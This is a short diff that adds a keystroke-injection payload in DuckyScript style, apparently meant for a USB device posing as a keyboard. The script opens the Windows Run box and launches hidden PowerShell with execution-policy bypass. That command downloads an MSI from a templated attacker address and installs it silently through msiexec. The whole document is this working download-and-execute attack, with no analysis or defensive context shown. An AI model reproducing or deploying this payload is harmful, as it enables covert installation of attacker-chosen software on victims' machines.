@@ -1,0 +1,8 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$f=$env:TEMP+'\a.msi';(New-Object
+STRING  Net.WebClient).DownloadFile('http://#IP#:#PORT#/a.msi',$f);Start-Process msiexec -ArgumentList
+STRING  '/i',$f,'/qn','/norestart' -Wait"
+ENTER
